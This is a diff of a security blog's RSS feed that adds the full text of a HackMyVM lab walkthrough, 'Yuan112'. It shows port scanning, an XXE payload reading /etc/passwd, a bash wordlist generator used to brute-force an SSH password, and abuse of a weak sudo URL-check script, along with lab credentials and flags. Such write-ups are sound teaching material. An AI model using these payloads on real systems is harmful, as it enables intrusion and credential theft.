@@ -1,37 +1,154 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Xml on Null Blog</title>
     <link>https://nvru.github.io/tags/xml/</link>
     <description>Recent content in Xml on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/xml/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Thu, 09 Jul 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/xml/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Yuan112 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/yuan112/</link>
       <pubDate>Thu, 09 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/yuan112/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.18&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify an XML External Entity (XXE) vulnerability to recover user credentials, gain initial access through SSH, and escalate privileges by abusing an insecure URL validation script executed with sudo.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/yuan112/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h2 id=&#34;rustscan&#34;&gt;RustScan&lt;/h2&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.18 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.62 (Debian)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Apache web server were exposed, so I began with web enumeration.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the yuan112 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.18</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify an XML External Entity (XXE) vulnerability to recover user credentials, gain initial access through SSH, and escalate privileges by abusing an insecure URL validation script executed with sudo.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hmv/yuan112/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h2 id="rustscan">RustScan</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.18 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.62 (Debian)
+</span></span></code></pre></div><p>Only SSH and an Apache web server were exposed, so I began with web enumeration.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h2 id="http-enumeration">HTTP Enumeration</h2>
+<p>Browsing to the website revealed a simple XML parser that accepted arbitrary XML input.</p>
+<p><img alt="XML Parser" loading="lazy" src="/images/hmv/yuan112/http.png"></p>
+<p>The page source did not contain any hidden endpoints or interesting comments.</p>
+<p>To verify how the application handled XML documents, I first submitted a simple payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#f92672">&lt;test&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;test1&gt;</span>
+</span></span><span style="display:flex;"><span>        <span style="color:#f92672">&lt;tname&gt;</span>null<span style="color:#f92672">&lt;/tname&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;/test1&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;/test&gt;</span>
+</span></span></code></pre></div><p>The server successfully parsed the XML, suggesting it was using an XML parser without additional protections.</p>
+<hr>
+<h2 id="xml-external-entity-xxe">XML External Entity (XXE)</h2>
+<p>Since the application accepted arbitrary XML, I tested it for XXE using a payload from PayloadsAllTheThings.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md">https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XXE%20Injection/README.md</a></li>
+</ul>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#75715e">&lt;?xml version=&#34;1.0&#34;?&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!DOCTYPE root [
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!ENTITY test SYSTEM &#34;file:///etc/passwd&#34;&gt;</span>
+</span></span><span style="display:flex;"><span>]&gt;
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;root&gt;</span>&amp;test;<span style="color:#f92672">&lt;/root&gt;</span>
+</span></span></code></pre></div><p>The payload successfully disclosed the contents of <code>/etc/passwd</code>.</p>
+<p><img alt="XXE Reading /etc/passwd" loading="lazy" src="/images/hmv/yuan112/xxe_etc_passwd.png"></p>
+<p>Among the discovered users was <code>tuf</code>.</p>
+<p>Further enumeration through XXE exposed credential data, although two characters of the password were missing.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tuf:KQNPHFqG**JHcYJossIe
+</span></span></code></pre></div><hr>
+<h2 id="recovering-the-password">Recovering the Password</h2>
+<p>Only two unknown characters remained, resulting in a relatively small search space.</p>
+<p>I generated every possible printable ASCII combination with the following script.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>chars<span style="color:#f92672">=()</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#f92672">{</span>32..126<span style="color:#f92672">}</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    chars<span style="color:#f92672">+=(</span><span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">$(</span>printf <span style="color:#e6db74">&#34;\\</span><span style="color:#66d9ef">$(</span>printf <span style="color:#e6db74">&#39;%03o&#39;</span> <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">)</span><span style="color:#e6db74">&#34;</span><span style="color:#66d9ef">)</span><span style="color:#e6db74">&#34;</span><span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> c1 in <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>chars[@]<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">for</span> c2 in <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">${</span>chars[@]<span style="color:#e6db74">}</span><span style="color:#e6db74">&#34;</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>        printf <span style="color:#e6db74">&#39;KQNPHFqG%s%sJHcYJossIe\n&#39;</span> <span style="color:#e6db74">&#34;</span>$c1<span style="color:#e6db74">&#34;</span> <span style="color:#e6db74">&#34;</span>$c2<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span> &gt; yuan112password.txt
+</span></span></code></pre></div><p>Using the generated wordlist against SSH eventually revealed the correct password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>KQNPHFqG6mJHcYJossIe
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: tuf
+</span></span><span style="display:flex;"><span>Password: KQNPHFqG6mJHcYJossIe
+</span></span></code></pre></div><p>I successfully authenticated over SSH.</p>
+<p><img alt="SSH Login" loading="lazy" src="/images/hmv/yuan112/ssh_as_tuf.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="tuf--root">tuf → root</h2>
+<p>The first thing I checked was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The output showed that <code>tuf</code> could execute <code>/opt/112.sh</code> as root without supplying a password.</p>
+<p><img alt="sudo permissions" loading="lazy" src="/images/hmv/yuan112/sudo_l.png"></p>
+<p>The script itself was not writable.</p>
+<p><img alt="No Permission" loading="lazy" src="/images/hmv/yuan112/no_permission.png"></p>
+<p>Inspecting its source code revealed the following logic.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/bin/bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>input_url<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>output_file<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;&#34;</span>
+</span></span><span style="display:flex;"><span>use_file<span style="color:#f92672">=</span>false
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>regex<span style="color:#f92672">=</span><span style="color:#e6db74">&#39;^https://maze-sec.com/[a-zA-Z0-9/]*$&#39;</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">while</span> getopts <span style="color:#e6db74">&#34;:u:o:&#34;</span> opt; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">case</span> <span style="color:#e6db74">${</span>opt<span style="color:#e6db74">}</span> in
+</span></span><span style="display:flex;"><span>        u<span style="color:#f92672">)</span> input_url<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$OPTARG<span style="color:#e6db74">&#34;</span> ;;
+</span></span><span style="display:flex;"><span>        o<span style="color:#f92672">)</span> output_file<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$OPTARG<span style="color:#e6db74">&#34;</span>; use_file<span style="color:#f92672">=</span>true ;;
+</span></span><span style="display:flex;"><span>        <span style="color:#ae81ff">\?</span><span style="color:#f92672">)</span> exit <span style="color:#ae81ff">1</span> ;;
+</span></span><span style="display:flex;"><span>        :<span style="color:#f92672">)</span> exit <span style="color:#ae81ff">1</span> ;;
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">esac</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[[</span> ! <span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span>~ ^https://maze-sec.com/ <span style="color:#f92672">]]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[[</span> ! <span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span>~ $regex <span style="color:#f92672">]]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    exit <span style="color:#ae81ff">1</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">((</span> RANDOM % <span style="color:#ae81ff">2</span> <span style="color:#f92672">))</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    result<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74"> is a good url.&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>    result<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;</span>$input_url<span style="color:#e6db74"> is not a good url.&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> <span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$use_file<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">=</span> true <span style="color:#f92672">]</span>; <span style="color:#66d9ef">then</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$result<span style="color:#e6db74">&#34;</span> &gt; <span style="color:#e6db74">&#34;</span>$output_file<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$result<span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
+</span></span></code></pre></div><p>The script validates that the supplied URL begins with <code>https://maze-sec.com/</code> and only contains alphanumeric characters and forward slashes.</p>
+<p>At first glance this appears safe, but the regular expression only validates the beginning of the supplied string. By abusing the validation, it is possible to access local resources instead of a remote URL.</p>
+<p>Since my exploit script was stored in /tmp, I changed to that directory before running it</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cd /tmp
+</span></span></code></pre></div><p>Executing the crafted payload resulted in arbitrary file access as root and ultimately provided access to the root password.</p>
+<p><img alt="Privilege Escalation" loading="lazy" src="/images/hmv/yuan112/exp_to_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tuf:KQNPHFqG6mJHcYJossIe
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:OArZQcW05k5QmPX8lKQ7
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{user-b1e12c74f19aac8e57f6fca1ff472905}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{root-538dc127225a0c97b060b1ff9570390a}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
